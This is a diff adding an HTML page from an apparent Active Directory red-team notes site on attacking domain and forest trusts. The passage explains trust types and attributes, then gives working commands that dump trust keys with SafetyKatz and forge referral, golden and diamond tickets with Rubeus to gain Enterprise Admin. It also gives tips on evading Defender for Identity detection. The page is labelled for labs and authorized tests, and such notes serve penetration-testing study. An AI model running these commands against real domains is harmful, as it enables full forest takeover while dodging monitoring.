@@ -1,0 +1,720 @@
+<!DOCTYPE html>
+<html lang="en" dir="ltr">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Trusts and Cross-Forest | AD notes</title>
+<meta name="description" content="Cross from child to parent, and from one forest to another, through trusts.">
+<link rel="alternate" hreflang="ar" href="../AD-Trusts-Cross-Forest.html">
+<meta property="og:type" content="website">
+<meta property="og:title" content="Trusts and Cross-Forest | AD notes">
+<meta property="og:description" content="Cross from child to parent, and from one forest to another, through trusts.">
+<meta property="og:url" content="https://f0xk3y.github.io/AD-Notes/en/AD-Trusts-Cross-Forest.html">
+<meta property="og:image" content="https://f0xk3y.github.io/AD-Notes/docs/share.png">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="icon" href="../assets/icon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="../assets/site.css">
+<script>try{var t=localStorage.getItem('theme');if(t)document.documentElement.dataset.theme=t}catch(e){}</script>
+</head>
+<body class="note" data-base="../" data-ui="{&quot;lang&quot;:&quot;en&quot;,&quot;copied&quot;:&quot;Copied&quot;,&quot;copyFail&quot;:&quot;Copy by hand&quot;,&quot;none&quot;:&quot;No results for “{q}”. Try a shorter word or the technique’s name.&quot;,&quot;other&quot;:&quot;Search the Arabic version&quot;,&quot;count&quot;:&quot;{n} results&quot;,&quot;first&quot;:&quot;First {m} of {n} results&quot;,&quot;fail&quot;:&quot;The search file did not load. Check that the assets folder is next to the pages.&quot;}">
+<svg class="sprite" aria-hidden="true"><symbol id="i-git" viewBox="0 0 16 16"><path fill="currentColor" d="M8 0a8 8 0 0 0-2.53 15.59c.4.07.55-.17.55-.38l-.01-1.49c-2.01.37-2.53-.49-2.69-.94-.09-.23-.48-.94-.82-1.13-.28-.15-.68-.52-.01-.53.63-.01 1.08.58 1.23.82.72 1.21 1.87.87 2.33.66.07-.52.28-.87.51-1.07-1.78-.2-3.64-.89-3.64-3.95 0-.87.31-1.59.82-2.15-.08-.2-.36-1.02.08-2.12 0 0 .67-.21 2.2.82a7.6 7.6 0 0 1 4 0c1.53-1.04 2.2-.82 2.2-.82.44 1.1.16 1.92.08 2.12.51.56.82 1.27.82 2.15 0 3.07-1.87 3.75-3.65 3.95.29.25.54.73.54 1.48l-.01 2.2c0 .21.15.46.55.38A8 8 0 0 0 8 0Z"/></symbol>
+<symbol id="i-search" viewBox="0 0 20 20"><path fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" d="M13.5 13.5 18 18M8.5 15a6.5 6.5 0 1 0 0-13 6.5 6.5 0 0 0 0 13Z"/></symbol>
+<symbol id="i-menu" viewBox="0 0 20 20"><path fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" d="M2 5h16M2 10h16M2 15h16"/></symbol>
+<symbol id="i-theme" viewBox="0 0 20 20"><circle cx="10" cy="10" r="7" fill="none" stroke="currentColor" stroke-width="2"/><path fill="currentColor" d="M10 3a7 7 0 0 1 0 14Z"/></symbol></svg>
+<a class="skip" href="#main">Skip to content</a>
+<header class="bar">
+<button type="button" class="ib menu" aria-expanded="false" aria-controls="nav"><svg aria-hidden="true"><use href="#i-menu"/></svg><span>Contents</span></button>
+<a class="brand" href="index.html">AD notes</a>
+<button type="button" class="ib find" aria-haspopup="dialog"><svg aria-hidden="true"><use href="#i-search"/></svg><span>Search the notes</span><kbd>/</kbd></button>
+<button type="button" class="ib theme" aria-label="Switch between light and dark" title="Switch between light and dark"><svg aria-hidden="true"><use href="#i-theme"/></svg></button>
+<a class="lang" href="../AD-Trusts-Cross-Forest.html" lang="ar" hreflang="ar">العربية</a>
+</header>
+<div class="layout">
+<nav id="nav" aria-label="Notes and sections"><ol class="path"><li class="band b1"><span class="held">You have a normal user</span><ol><li><a class="stop" href="AD-Enumeration-Cheatsheet.html" dir="ltr">Enumeration</a></li><li><a class="stop" href="Windows-Local-PrivEsc.html" dir="ltr">Windows Local PrivEsc</a></li><li><a class="stop" href="AD-Privilege-Escalation.html" dir="ltr">AD Privilege Escalation</a></li></ol></li><li class="band b2"><span class="held">You are admin on a machine</span><ol><li><a class="stop" href="AD-Lateral-Movement.html" dir="ltr">Lateral Movement</a></li><li><a class="stop" href="AD-Credential-Dumping.html" dir="ltr">Credential Dumping</a></li><li><a class="stop" href="AD-Kerberos-Delegation.html" dir="ltr">Kerberos Delegation</a></li></ol></li><li class="band b3"><span class="held">You are Domain Admin</span><ol><li><a class="stop" href="AD-Domain-Persistence.html" dir="ltr">Domain Persistence</a></li><li class="cur"><a class="stop" href="AD-Trusts-Cross-Forest.html" aria-current="page" dir="ltr">Trusts and Cross-Forest</a><ol class="toc"><li><a href="#AD-Trusts-Cross-Forest-s2">OPSEC key</a></li><li><a href="#AD-Trusts-Cross-Forest-s3">0. The big picture</a></li><li><a href="#AD-Trusts-Cross-Forest-s4">The basics: Direction, Transitivity, Types and the Trust Key</a><ol><li><a href="#AD-Trusts-Cross-Forest-s5">TDO (Trusted Domain Object)</a></li><li><a href="#AD-Trusts-Cross-Forest-s6">Trust direction ≠ access direction</a></li><li><a href="#AD-Trusts-Cross-Forest-s7">Transitivity</a></li><li><a href="#AD-Trusts-Cross-Forest-s8">Trust types</a></li><li><a href="#AD-Trusts-Cross-Forest-s9">The Trust Key and the trust account</a></li><li><a href="#AD-Trusts-Cross-Forest-s10">trustAttributes (MS-ADTS)</a></li></ol></li><li><a href="#AD-Trusts-Cross-Forest-s11">1. Kerberos across trusts (Referral / Inter-realm TGT)</a></li><li><a href="#AD-Trusts-Cross-Forest-s12">2. Child → Parent (Forest Root): Enterprise Admin</a><ol><li><a href="#AD-Trusts-Cross-Forest-s13">The idea: SID History</a></li><li><a href="#AD-Trusts-Cross-Forest-s14">2.1 Trust Key (Trust Tickets)</a></li><li><a href="#AD-Trusts-Cross-Forest-s15">2.2 The child's krbtgt (the easiest)</a></li><li><a href="#AD-Trusts-Cross-Forest-s16">2.3 Without the trust key or krbtgt: Unconstrained Delegation</a></li></ol></li><li><a href="#AD-Trusts-Cross-Forest-s17">3. External Trusts and Forest Trusts: SID Filtering</a><ol><li><a href="#AD-Trusts-Cross-Forest-s18">3.1 The Trust Key across an External Trust</a></li><li><a href="#AD-Trusts-Cross-Forest-s19">3.2 SID Filtering and its gap (RID &gt; 1000)</a></li><li><a href="#AD-Trusts-Cross-Forest-s20">3.3 AD CS across the forest</a></li></ol></li><li><a href="#AD-Trusts-Cross-Forest-s21">4. Cross-Forest RBCD</a></li><li><a href="#AD-Trusts-Cross-Forest-s22">5. Foreign Security Principals (FSPs) and ACLs across the forest</a><ol><li><a href="#AD-Trusts-Cross-Forest-s23">5.0 Background you need: group types and scopes</a></li><li><a href="#AD-Trusts-Cross-Forest-s24">5.1 FSPs and external ACLs</a></li></ol></li><li><a href="#AD-Trusts-Cross-Forest-s26">6. PAM Trust (Bastion / Red Forest)</a></li><li><a href="#AD-Trusts-Cross-Forest-s27">7. Trusting → Trusted with the trust account (the reverse direction)</a></li><li><a href="#AD-Trusts-Cross-Forest-s28">8. Abusing Trust Transitivity</a></li><li><a href="#AD-Trusts-Cross-Forest-s29">Detection and protection</a></li><li><a href="#AD-Trusts-Cross-Forest-s30">References</a></li></ol></li></ol></li><li class="band b0"><span class="held">At any stage</span><ol><li><a class="stop" href="AD-Operational-Tips.html" dir="ltr">Operational Tips</a></li></ol></li></ol></nav>
+<main id="main" tabindex="-1"><article class="prose">
+<h1 id="AD-Trusts-Cross-Forest-s1">Active Directory – Trust Attacks (Cross-Domain &amp; Cross-Forest)</h1>
+<p class="need b3"><span>Where you start:</span> You are Domain Admin</p>
+
+<blockquote>
+<p class="k k-intro">Notes on attacking across trusts: from <strong>Child to Forest Root</strong> (Enterprise Admin), across <strong>External / Forest trusts</strong> (SID Filtering and how to deal with it), <strong>Cross-Forest RBCD</strong>, <strong>Foreign Security Principals</strong>, <strong>PAM Trust</strong>, the <strong>Trust Account</strong>, and <strong>Trust Transitivity</strong>. Every technique comes with the idea in pictures, the commands and OPSEC.</p>
+<p class="k k-warn">For use in labs and authorized tests only.</p>
+</blockquote>
+<h3 id="AD-Trusts-Cross-Forest-s2">OPSEC key <a class="anchor" href="#AD-Trusts-Cross-Forest-s2" aria-label="Link to this section">#</a></h3>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>Symbol</th>
+<th>Meaning</th>
+</tr>
+</thead><tbody><tr>
+<td><span class="sig low" role="img" aria-label="Quiet"></span></td>
+<td>Quiet: hard to detect</td>
+</tr>
+<tr>
+<td><span class="sig med" role="img" aria-label="Medium"></span></td>
+<td>Medium: may get logged</td>
+</tr>
+<tr>
+<td><span class="sig high" role="img" aria-label="Loud"></span></td>
+<td>Loud: easily detected (MDI / SIEM)</td>
+</tr>
+</tbody></table></div>
+<h2 id="AD-Trusts-Cross-Forest-s3"><span class="num">0.</span> The big picture <a class="anchor" href="#AD-Trusts-Cross-Forest-s3" aria-label="Link to this section">#</a></h2>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>Trust type</th>
+<th>SID Filtering?</th>
+<th>Attack</th>
+<th>Result</th>
+</tr>
+</thead><tbody><tr>
+<td><strong>Parent-Child / Tree-Root</strong> (inside the forest)</td>
+<td>❌ No</td>
+<td>Trust key or krbtgt + <strong>SID History (519)</strong></td>
+<td><strong>Enterprise Admin</strong> on the whole forest</td>
+</tr>
+<tr>
+<td><strong>External</strong></td>
+<td>✅ Yes (RID &lt; 1000 is removed)</td>
+<td>Trust key → referral TGT</td>
+<td><strong>Explicitly shared</strong> resources only</td>
+</tr>
+<tr>
+<td><strong>Forest</strong> (without SID history)</td>
+<td>✅ Yes</td>
+<td>Trust key, RBCD, FSPs, ACLs</td>
+<td>Depends on the rights available</td>
+</tr>
+<tr>
+<td><strong>Forest + SID History enabled</strong></td>
+<td>⚠️ Partial (RID ≥ 1000 passes)</td>
+<td>Trust key + the SID of a group with <strong>RID &gt; 1000</strong></td>
+<td>That group&#39;s privileges in the other forest</td>
+</tr>
+<tr>
+<td><strong>PAM Trust</strong> (Bastion ↔ Production)</td>
+<td>—</td>
+<td>Shadow Principals</td>
+<td><strong>EA/DA on Production</strong></td>
+</tr>
+</tbody></table></div>
+<blockquote>
+<p class="k k-tip"><strong>The golden rule:</strong> the <strong>forest</strong> is the security boundary, not the domain. Any DA in any child domain = <strong>EA on the whole forest</strong> (this is &quot;working as intended&quot;, not a misconfiguration).</p>
+</blockquote>
+<h2 id="AD-Trusts-Cross-Forest-s4">The basics: Direction, Transitivity, Types and the Trust Key <a class="anchor" href="#AD-Trusts-Cross-Forest-s4" aria-label="Link to this section">#</a></h2>
+<h3 id="AD-Trusts-Cross-Forest-s5">TDO (Trusted Domain Object) <a class="anchor" href="#AD-Trusts-Cross-Forest-s5" aria-label="Link to this section">#</a></h3>
+<p class="k k-note">Every trust is stored in AD as a <strong>Trusted Domain Object</strong> (<code>objectClass=trustedDomain</code>) under <code>CN=System</code> in the domain. The TDO holds the trust&#39;s type, direction and <strong><code>trustAttributes</code></strong> (transitivity, SID filtering, delegation...), in other words everything that decides how the DCs trust each other.</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>Get-ADTrust -Filter * | select Source,Target,Direction,TrustAttributes,ForestTransitive,IntraForest,DisallowTransivity,SelectiveAuthentication,SIDFilteringForestAware,SIDFilteringQuarantined,TGTDelegation  <span class="c"> # <bdi dir="ltr">AD Module</bdi></span>
+Get-ADObject -LDAPFilter '(objectClass=trustedDomain)' -Properties * | select name,trustDirection,trustAttributes,objectGUID
+Get-DomainTrust ; Get-ForestTrust                                                      <span class="c"> # <bdi dir="ltr">PowerView</bdi></span>
+nltest /domain_trusts /all_trusts /v                                                   <span class="c"> # <bdi dir="ltr">native</bdi></span></code></pre></div>
+<h3 id="AD-Trusts-Cross-Forest-s6">Trust direction ≠ access direction <a class="anchor" href="#AD-Trusts-Cross-Forest-s6" aria-label="Link to this section">#</a></h3>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>Term</th>
+<th>Meaning</th>
+</tr>
+</thead><tbody><tr>
+<td><strong>Trusting domain</strong> (Resource domain)</td>
+<td>The domain that trusts → it has the resources, and sees the trust as <strong>Outbound</strong></td>
+</tr>
+<tr>
+<td><strong>Trusted domain</strong> (Account domain)</td>
+<td>The domain that is trusted → its users can reach the other one, and it sees the trust as <strong>Inbound</strong></td>
+</tr>
+<tr>
+<td><strong>Bidirectional</strong></td>
+<td>Really <strong>2 trusts</strong> (one in each direction), with each domain both trusting and trusted</td>
+</tr>
+</tbody></table></div>
+<p class="k k-note"><strong>Explanation:</strong> when attacking, what matters is the <strong>access direction</strong>, not the trust direction (harmj0y). If <code>A</code> trusts <code>B</code>: from <code>A</code> the trust appears <strong>Outbound</strong>, from <code>B</code> it appears <strong>Inbound</strong>, and access goes from <code>B</code> to <code>A</code>.</p>
+<h3 id="AD-Trusts-Cross-Forest-s7">Transitivity <a class="anchor" href="#AD-Trusts-Cross-Forest-s7" aria-label="Link to this section">#</a></h3>
+<figure><img src="../images/trust-transitivity-sketch.png" alt="Your transitivity sketch" width="360" height="500" loading="lazy" decoding="async"><figcaption>Your sketch: (1) if <code>A → B</code> is non-transitive, <code>A</code> cannot reach <code>C</code> even if <code>B ↔ C</code> (X). (2) and (3) when the trusts are transitive, access passes through <code>B</code> in the directions the trusts allow.</figcaption></figure>
+<ul>
+<li><strong>Non-transitive:</strong> used by <strong>the two parties only</strong>; a third domain that has a trust with one of them cannot pass through.</li>
+<li><strong>Transitive:</strong> acts as a <strong>bridge</strong> for any domain connected to it.</li>
+<li class="k k-warn"><strong>(dirkjanm)</strong> transitivity works <strong>inside the forest only</strong>. A <strong>forest trust</strong> itself does not chain: if <code>A ↔ B</code> and <code>B ↔ C</code> (forest trusts), then <strong><code>A</code> cannot reach <code>C</code></strong>. The other forest only accepts the SIDs in <code>msDS-TrustForestTrustInfo</code> (updated every ~24 hours).</li>
+<li>🔬 <strong>CVE-2020-0665 (dirkjanm):</strong> a vulnerability that used to get past this non-transitivity (a fake domain SID in the trust info → local admin on a server in the other forest). It was closed in <strong>February 2020</strong>: machines now reject SIDs local to their own domain inside the ticket (Event <strong>4675</strong>).</li>
+</ul>
+<h3 id="AD-Trusts-Cross-Forest-s8">Trust types <a class="anchor" href="#AD-Trusts-Cross-Forest-s8" aria-label="Link to this section">#</a></h3>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>Type</th>
+<th>Where</th>
+<th>Direction</th>
+<th>Transitive?</th>
+<th>How it is created</th>
+<th>SID Filtering by default</th>
+</tr>
+</thead><tbody><tr>
+<td><strong>Parent-Child</strong></td>
+<td>Same forest / tree</td>
+<td>↔</td>
+<td>✅</td>
+<td>Automatically</td>
+<td>❌ (inside the forest)</td>
+</tr>
+<tr>
+<td><strong>Tree-Root</strong></td>
+<td>Same forest, a new tree</td>
+<td>↔</td>
+<td>✅</td>
+<td>Automatically</td>
+<td>❌</td>
+</tr>
+<tr>
+<td><strong>Shortcut</strong> (cross-link)</td>
+<td>Same forest</td>
+<td>→ or ↔</td>
+<td>✅</td>
+<td>By hand (shortens referrals)</td>
+<td>❌</td>
+</tr>
+<tr>
+<td><strong>Forest</strong></td>
+<td>Between the root domains of forests</td>
+<td>→ or ↔</td>
+<td>✅ Between the two forests only</td>
+<td>By hand</td>
+<td>✅</td>
+</tr>
+<tr>
+<td><strong>External</strong></td>
+<td>A specific domain outside the forest</td>
+<td>→ or ↔</td>
+<td>❌</td>
+<td>By hand</td>
+<td>✅ (quarantine)</td>
+</tr>
+<tr>
+<td><strong>Realm</strong> (MIT)</td>
+<td>A non-Windows Kerberos realm</td>
+<td>→ or ↔</td>
+<td>Depends on the setup</td>
+<td>By hand</td>
+<td>—</td>
+</tr>
+</tbody></table></div>
+<h3 id="AD-Trusts-Cross-Forest-s9">The Trust Key and the trust account <a class="anchor" href="#AD-Trusts-Cross-Forest-s9" aria-label="Link to this section">#</a></h3>
+<figure><img src="../images/diag-trust-keys-accounts.png" alt="Trust accounts in a two-way trust" width="1500" height="470" loading="lazy" decoding="async"><figcaption>Each domain has a <strong>TDO</strong> for the other domain and a <strong>trust account</strong> named <strong>the other domain&#39;s NetBIOS name + <code>$</code></strong>: in <code>sevenkingdoms.local</code> you find <strong><code>ESSOS$</code></strong>, and in <code>essos.local</code> you find <strong><code>SEVENKINGDOMS$</code></strong>. That account&#39;s &quot;password&quot; (NT hash) = <strong>the trust key</strong>.</figcaption></figure>
+<ul>
+<li>The <strong>trust key</strong> is created with the trust and encrypts the <strong>inter-realm (referral) TGTs</strong> that pass between the two domains.</li>
+<li>Each direction has an <strong>[In]</strong> and an <strong>[Out]</strong> key. For the first <strong>30 days</strong> both have the same password (the same RC4), after which they differ, and AES keys use a different salt for each direction (dirkjanm).</li>
+<li><code>lsadump::trust /patch</code> shows you the [In] and the [Out], while DCSync on the TDO by GUID or on the <code>$</code> account returns the keys of one side only → use the right key for the direction you are forging.</li>
+<li>The trust account is treated in the other domain as an ordinary <strong>Domain User</strong> (section 7), and can add up to <strong>10 machines</strong> (section 4).</li>
+</ul>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>SafetyKatz.exe &quot;lsadump::trust /patch&quot; &quot;exit&quot;                                   <span class="c"> # <bdi dir="ltr">on the DC: [In] and [Out] for every trust</bdi></span>
+SafetyKatz.exe &quot;lsadump::dcsync /user:dcorp\mcorp$&quot; &quot;exit&quot;                       <span class="c"> # <bdi dir="ltr">the trust account</bdi></span>
+Get-ADReplAccount -SamAccountName eu$ -Server us-dc                             <span class="c"> # <bdi dir="ltr">DSInternals</bdi></span></code></pre></div>
+<h3 id="AD-Trusts-Cross-Forest-s10"><code>trustAttributes</code> (MS-ADTS) <a class="anchor" href="#AD-Trusts-Cross-Forest-s10" aria-label="Link to this section">#</a></h3>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>Flag</th>
+<th>Value</th>
+<th>Meaning</th>
+<th>In <code>Get-ADTrust</code></th>
+</tr>
+</thead><tbody><tr>
+<td><code>NON_TRANSITIVE</code></td>
+<td><code>0x1</code></td>
+<td>The trust is not transitive (External / Realm)</td>
+<td><code>DisallowTransivity</code></td>
+</tr>
+<tr>
+<td><code>UPLEVEL_ONLY</code></td>
+<td><code>0x2</code></td>
+<td>Windows 2000 and newer only</td>
+<td><code>UplevelOnly</code></td>
+</tr>
+<tr>
+<td><code>QUARANTINED_DOMAIN</code></td>
+<td><code>0x4</code></td>
+<td>The domain is in quarantine → strict SID Filtering</td>
+<td><code>SIDFilteringQuarantined</code></td>
+</tr>
+<tr>
+<td><code>FOREST_TRANSITIVE</code></td>
+<td><code>0x8</code></td>
+<td>A forest trust between root domains</td>
+<td><code>ForestTransitive</code></td>
+</tr>
+<tr>
+<td><code>CROSS_ORGANIZATION</code></td>
+<td><code>0x10</code></td>
+<td>A trust with another organization → <strong>Selective Authentication</strong></td>
+<td><code>SelectiveAuthentication</code></td>
+</tr>
+<tr>
+<td><code>WITHIN_FOREST</code></td>
+<td><code>0x20</code></td>
+<td>The other domain is in the same forest</td>
+<td><code>IntraForest</code></td>
+</tr>
+<tr>
+<td><code>TREAT_AS_EXTERNAL</code></td>
+<td><code>0x40</code></td>
+<td>The forest trust is treated as external for SID filtering → <strong>SID History allowed (RID ≥ 1000)</strong></td>
+<td><code>SIDFilteringForestAware</code></td>
+</tr>
+<tr>
+<td><code>USES_RC4_ENCRYPTION</code></td>
+<td><code>0x80</code></td>
+<td>A Realm (MIT) trust uses RC4</td>
+<td><code>UsesRC4Encryption</code></td>
+</tr>
+<tr>
+<td><code>USES_AES_KEYS</code></td>
+<td><code>0x100</code></td>
+<td>TGTs across the trust use AES</td>
+<td><code>UsesAESKeys</code></td>
+</tr>
+<tr>
+<td><code>CROSS_ORGANIZATION_NO_TGT_DELEGATION</code></td>
+<td><code>0x200</code></td>
+<td>Tickets across the trust <strong>cannot</strong> be delegated</td>
+<td>—</td>
+</tr>
+<tr>
+<td><code>PIM_TRUST</code></td>
+<td><code>0x400</code></td>
+<td>With <code>0x40</code> → <strong>PAM trust</strong>: even privileged SIDs pass</td>
+<td>—</td>
+</tr>
+<tr>
+<td><code>CROSS_ORGANIZATION_ENABLE_TGT_DELEGATION</code></td>
+<td><code>0x800</code></td>
+<td>Tickets across the trust <strong>may</strong> be delegated (after KB4490425)</td>
+<td>—</td>
+</tr>
+<tr>
+<td><code>DISABLE_AUTH_TARGET_VALIDATION</code></td>
+<td><code>0x1000</code></td>
+<td>Turns off domain name validation in NTLM pass-through</td>
+<td>—</td>
+</tr>
+</tbody></table></div>
+<p class="k k-note"><strong>Explanation:</strong> the values come from MS-ADTS. The mapping to <code>Get-ADTrust</code> property names is not stated explicitly in Microsoft&#39;s docs (I left <code>TGTDelegation</code> in particular blank because I am not sure which bit it reads, so look at <code>0x200</code> / <code>0x800</code> in <code>TrustAttributes</code> itself), but the evidence is clear: the PAM trust in the labofapenetrationtester blog shows <code>TrustAttributes = 1096</code> = <code>0x400 + 0x40 + 0x8</code> together with <code>SIDFilteringForestAware = True</code> and <code>ForestTransitive = True</code>. The course itself says: <strong><code>SIDFilteringForestAware = True</code> means SID History is allowed across the forest trust</strong>.</p>
+<blockquote>
+<p class="k k-lab"><strong>Worked example: read any trust in 30 seconds</strong><br>
+<code>Get-ADTrust -Filter *</code> → for each trust look at: <strong>Direction</strong> (who can reach whom) → <strong>IntraForest</strong> (True = inside the forest → SID History works → child = root) → <strong>ForestTransitive / DisallowTransivity</strong> (forest or external) → <strong>SIDFilteringForestAware</strong> (True = groups with RID ≥ 1000 can be injected) → <strong>SIDFilteringQuarantined</strong> (True = strict) → <strong>SelectiveAuthentication</strong> (True = &quot;Allowed to authenticate&quot; is required) → <strong>does TrustAttributes contain <code>0x800</code>?</strong> (TGT delegation is open across the trust → Unconstrained + coercion across the forest is possible).</p>
+</blockquote>
+<h2 id="AD-Trusts-Cross-Forest-s11"><span class="num">1.</span> Kerberos across trusts (Referral / Inter-realm TGT) <a class="anchor" href="#AD-Trusts-Cross-Forest-s11" aria-label="Link to this section">#</a></h2>
+<p class="k k-note"><strong>The idea:</strong> the Parent DC trusts the referral TGT <strong>because it is encrypted with the trust key</strong>, exactly like the Golden Ticket idea. Whoever holds the <strong>trust key</strong> can forge a referral TGT <strong>with any contents</strong> (including SID History).</p>
+<blockquote>
+<p class="k k-lab"><strong>Worked example: see the referral with your own eyes</strong><br>
+As <code>studentx</code> in <code>dollarcorp</code>: <code>dir \\mcorp-dc.moneycorp.local\SYSVOL</code> → then <code>klist</code> shows 3 tickets: <code>krbtgt/DOLLARCORP.MONEYCORP.LOCAL</code> (your TGT), <code>krbtgt/MONEYCORP.LOCAL</code> (the <strong>inter-realm referral TGT</strong> your DC gave you, encrypted with the trust key), and <code>cifs/mcorp-dc.moneycorp.local</code> (from the root DC). That second ticket is the one we forge in trust key attacks.</p>
+</blockquote>
+<h2 id="AD-Trusts-Cross-Forest-s12"><span class="num">2.</span> Child → Parent (Forest Root): Enterprise Admin <a class="anchor" href="#AD-Trusts-Cross-Forest-s12" aria-label="Link to this section">#</a></h2>
+<h3 id="AD-Trusts-Cross-Forest-s13">The idea: SID History <a class="anchor" href="#AD-Trusts-Cross-Forest-s13" aria-label="Link to this section">#</a></h3>
+<p><strong><code>sIDHistory</code></strong> is a user attribute made for migration: when a user moves from one domain to another they get a new SID and the old SID is placed in <code>sIDHistory</code> → so they keep their old permissions. The PAC inside the ticket carries these SIDs (the <strong>ExtraSids</strong> field).</p>
+<p class="k k-target"><strong>Abuse:</strong> we forge a ticket containing <strong><code>/sids:&lt;SID of Enterprise Admins (RID 519) in the root&gt;</code></strong> → the root DC sees us as <strong>Enterprise Admin</strong>. Inside the forest there is <strong>no SID Filtering</strong> → the SID passes. Two methods:</p>
+<h3 id="AD-Trusts-Cross-Forest-s14">2.1 Trust Key (Trust Tickets) <a class="anchor" href="#AD-Trusts-Cross-Forest-s14" aria-label="Link to this section">#</a></h3>
+<p><strong>1) Extract the trust key</strong> (the <strong>[In]</strong> key from the child to the parent):</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>SafetyKatz.exe &quot;lsadump::trust /patch&quot; &quot;exit&quot;                      <span class="c"> # <bdi dir="ltr">on the child DC</bdi></span>
+SafetyKatz.exe &quot;lsadump::dcsync /user:dcorp\mcorp$&quot; &quot;exit&quot;          <span class="c"> # <bdi dir="ltr">the trust account = the parent's name + $</bdi></span>
+SafetyKatz.exe &quot;lsadump::lsa /patch&quot; &quot;exit&quot;</code></pre></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">or: the Trusted Domain Object (TDO) + DCSync by GUID</bdi></span>
+Get-ADObject -LDAPFilter '(objectClass=trustedDomain)' | select name,objectguid
+SafetyKatz.exe &quot;lsadump::dcsync /guid:{&lt;objectguid&gt;}&quot; &quot;exit&quot;</code></pre></div>
+<p><strong>2) Forge the referral TGT and use it:</strong></p>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/GhostPack/Rubeus"><svg aria-hidden="true"><use href="#i-git"/></svg>GhostPack/Rubeus</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>Rubeus.exe silver /service:krbtgt/&lt;PARENT.DOMAIN&gt; /aes256:&lt;trust key&gt; /sid:&lt;child domain SID&gt; /sids:&lt;parent SID&gt;-519 /ldap /user:Administrator /nowrap
+Rubeus.exe asktgs /service:http/mcorp-dc.MONEYCORP.LOCAL /dc:mcorp-dc.MONEYCORP.LOCAL /ptt /ticket:&lt;FORGED TICKET&gt;
+winrs -r:mcorp-dc.moneycorp.local cmd</code></pre></div>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>Option</th>
+<th>Meaning</th>
+</tr>
+</thead><tbody><tr>
+<td><code>silver</code></td>
+<td>We forge a &quot;TGS&quot; for the service <code>krbtgt/&lt;the other domain&gt;</code> = the referral TGT</td>
+</tr>
+<tr>
+<td><code>/rc4</code> or <code>/aes256</code></td>
+<td>The <strong>trust&#39;s</strong> hash / key</td>
+</tr>
+<tr>
+<td><code>/sid</code></td>
+<td>The SID of the <strong>current</strong> domain (the child)</td>
+</tr>
+<tr>
+<td><code>/sids</code></td>
+<td>The SID of the <strong>Enterprise Admins</strong> group in the parent (<code>&lt;parent SID&gt;-519</code>)</td>
+</tr>
+<tr>
+<td><code>/ldap</code></td>
+<td>Fetches the PAC data from the current domain&#39;s DC (so the ticket looks real)</td>
+</tr>
+<tr>
+<td><code>/user</code></td>
+<td>The user the ticket is made for</td>
+</tr>
+</tbody></table></div>
+<h3 id="AD-Trusts-Cross-Forest-s15">2.2 The child&#39;s krbtgt (the easiest) <a class="anchor" href="#AD-Trusts-Cross-Forest-s15" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">Golden ticket + SID History for Enterprise Admins</bdi></span>
+Rubeus.exe golden /user:Administrator /id:500 /domain:us.techcorp.local /sid:&lt;child SID&gt; /groups:513 /sids:&lt;root SID&gt;-519 /aes256:&lt;child krbtgt AES&gt; /ptt
+SafetyKatz.exe &quot;kerberos::golden /user:Administrator /domain:dollarcorp.moneycorp.local /sid:&lt;child SID&gt; /sids:&lt;root SID&gt;-519 /krbtgt:&lt;child krbtgt NTLM&gt; /ptt&quot; &quot;exit&quot;</code></pre></div>
+<p class="k k-note"><strong>Quieter (OPSEC): impersonate the DC itself:</strong></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">the user = the DC account, and the SIDs = Domain Controllers (516) in the root + Enterprise Domain Controllers (S-1-5-9)</bdi></span>
+Rubeus.exe golden /user:dcorp-dc$ /id:1000 /domain:dollarcorp.moneycorp.local /sid:&lt;child SID&gt; /groups:513 /sids:&lt;root SID&gt;-516,S-1-5-9 /aes256:&lt;child krbtgt AES&gt; /dc:DCORP-DC.dollarcorp.moneycorp.local /ptt
+SafetyKatz.exe &quot;lsadump::dcsync /user:mcorp\krbtgt /domain:moneycorp.local&quot; &quot;exit&quot;
+
+<span class="c"># <bdi dir="ltr">or a Diamond ticket with the same SIDs (the quietest – a real, modified ticket)</bdi></span>
+Rubeus.exe diamond /krbkey:&lt;child krbtgt AES&gt; /tgtdeleg /enctype:aes /ticketuser:dcorp-dc$ /ticketuserid:1000 /domain:dollarcorp.moneycorp.local /dc:dcorp-dc.dollarcorp.moneycorp.local /sids:&lt;root SID&gt;-516,S-1-5-9 /createnetonly:C:\Windows\System32\cmd.exe /show /ptt</code></pre></div>
+<p class="k k-note"><strong>Why is it quieter?</strong> A DC account performing <strong>replication</strong> with the root DC is <strong>perfectly normal</strong> → DCSync from a &quot;DC&quot; is not abnormal. But an Administrator from the child running DCSync on the root = an obvious alert. Diamond also avoids the look of a forged ticket on both the child DC and the root DC.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig high" role="img" aria-label="Loud"></span> A ticket with SID History for <strong>519</strong> coming from a child domain is detected by MDI (&quot;Suspicious SID History&quot;). The <strong>DC identity (516 + S-1-5-9)</strong> version and the <strong>Diamond</strong> are much quieter.</p>
+<h3 id="AD-Trusts-Cross-Forest-s16">2.3 Without the trust key or krbtgt: Unconstrained Delegation <a class="anchor" href="#AD-Trusts-Cross-Forest-s16" aria-label="Link to this section">#</a></h3>
